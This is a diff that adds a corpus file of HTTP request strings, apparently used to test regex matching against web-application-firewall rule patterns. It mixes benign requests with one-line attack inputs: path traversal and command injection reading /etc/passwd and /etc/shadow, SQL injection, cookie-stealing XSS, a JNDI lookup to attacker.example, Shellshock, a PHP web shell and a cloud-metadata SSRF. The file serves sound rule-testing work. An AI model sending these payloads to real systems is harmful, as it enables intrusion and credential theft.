@@ -1,0 +1,30 @@
+# Request strings written for cg-pcre2's corpora (README.md "Subjects"). Each
+# line is one subject for every CRS pattern, lowercased for rules that use
+# t:lowercase. Lines starting with "#" and blank lines are skipped.
+GET / HTTP/1.1
+GET /index.php?id=42&sort=name HTTP/1.1
+POST /login HTTP/1.1
+Host: www.example.com
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Content-Type: application/x-www-form-urlencoded
+Content-Type: multipart/form-data; boundary=----pcre2
+Content-Type: application/json; charset=utf-8
+Cookie: session=0123456789abcdef; theme=dark
+Referer: https://www.example.com/search?q=regex
+username=alice&password=hunter2&remember=on
+{"user": "bob", "roles": ["admin", "dev"], "active": true}
+/static/css/site.min.css
+/wp-login.php?redirect_to=%2Fwp-admin%2F
+/download?file=../../../../etc/passwd
+/cgi-bin/test.cgi?cmd=;cat%20/etc/shadow
+id=1' OR '1'='1' -- 
+id=1 UNION SELECT username, password FROM users
+q=<script>alert(document.cookie)</script>
+q=<img src=x onerror=alert(1)>
+name=${jndi:ldap://attacker.example/a}
+() { :; }; /bin/sh -c id
+data=<?php system($_GET['c']); ?>
+url=http://169.254.169.254/latest/meta-data/
+path=C:\Windows\System32\drivers\etc\hosts
+x=%00%0d%0aSet-Cookie:%20pwned=1
